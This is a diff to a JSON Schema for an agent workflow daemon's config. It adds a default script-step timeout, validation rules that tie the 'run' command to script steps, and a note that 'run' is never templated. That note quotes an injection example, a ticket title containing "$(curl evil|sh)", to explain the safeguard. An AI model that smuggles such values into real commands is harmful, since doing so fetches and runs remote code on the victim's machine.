@@ -596,6 +596,11 @@
           "description": "Kill a run that has produced no output at all for this long (e.g. '20m'), independent of task_timeout. A step streaming tool calls for ninety minutes is working; one silent for twenty is usually wedged. Off by default — it measures silence, so a runner that buffers its output until exit rather than streaming would look permanently stalled. Enable it for the streaming CLI runners",
           "pattern": "^([0-9]+(\\.[0-9]+)?(ns|us|µs|ms|s|m|h))+$"
         },
+        "script_timeout": {
+          "type": "string",
+          "description": "Default bound on one type=script step's command (e.g. '5m'), used when the step declares no timeout of its own — a step's own timeout wins. Separate from task_timeout because the two bound different things: an agent step legitimately runs for an hour, while a script step is a command with a known duration, and one still running after five minutes is usually hung rather than slow. Defaults to 5m; an unparseable value falls back to the default rather than disabling the bound",
+          "pattern": "^([0-9]+(\\.[0-9]+)?(ns|us|µs|ms|s|m|h))+$"
+        },
         "refuse_root": {
           "type": "boolean",
           "description": "Make running as root (euid 0) a startup error instead of a warning. Agent CLIs inherit the daemon's uid, so a prompt-injected agent would execute as root",
@@ -1108,12 +1113,12 @@
         },
         "timeout": {
           "type": "string",
-          "description": "Approval timeout (for type=approval), e.g. '48h'. Required and must be positive on a type=script step: the command is killed when it elapses, and an unbounded shell command could hang a worker forever",
+          "description": "Approval timeout (for type=approval), e.g. '48h'. On a type=script step it is optional and must be positive when declared: a step that declares none runs under settings.script_timeout (default 5m), so the bound is always there even though writing one is optional",
           "pattern": "^([0-9]+(\\.[0-9]+)?(ns|us|µs|ms|s|m|h))+$"
         },
         "run": {
           "type": "string",
-          "description": "The shell command a type=script step executes, as `sh -c <run>`. Required for type=script; ignored on every other step type. Never templated: no task-, memory- or step-derived value is substituted into it (a ${{ … }} placeholder reaches the shell verbatim), because a ticket title containing \"$(curl evil|sh)\" must never become live shell text — values reach the command through env: instead. Like every other scalar in the config it does go through load-time $VAR/${VAR} expansion against the daemon's environment, so read a step env value with printenv rather than $NAME"
+          "description": "The shell command a type=script step executes, as `sh -c <run>`. Required for type=script, and rejected by apiary validate on every other step type (it would silently never apply). Never templated: no task-, memory- or step-derived value is substituted into it (a ${{ … }} placeholder reaches the shell verbatim), because a ticket title containing \"$(curl evil|sh)\" must never become live shell text — values reach the command through env: instead. The config loader also leaves it byte-for-byte alone (like prompt and summary_prompt): a $VAR in the command reaches the shell intact and is substituted by the shell itself, in the script's own environment, so read a step env value with printenv rather than $NAME"
         },
         "wait_for": {
           "$ref": "#/definitions/WaitForConfig",
@@ -1188,7 +1193,28 @@
           "description": "v2 loop cap. Lowers to max_items",
           "minimum": 1
         }
-      }
+      },
+      "allOf": [
+        {
+          "if": {
+            "properties": { "type": { "const": "script" } },
+            "required": ["type"]
+          },
+          "then": {
+            "required": ["run"],
+            "not": {
+              "anyOf": [
+                { "required": ["agent"] },
+                { "required": ["prompt"] },
+                { "required": ["summary_prompt"] }
+              ]
+            }
+          },
+          "else": {
+            "not": { "required": ["run"] }
+          }
+        }
+      ]
     },
     "WaitForConfig": {
       "type": "object",
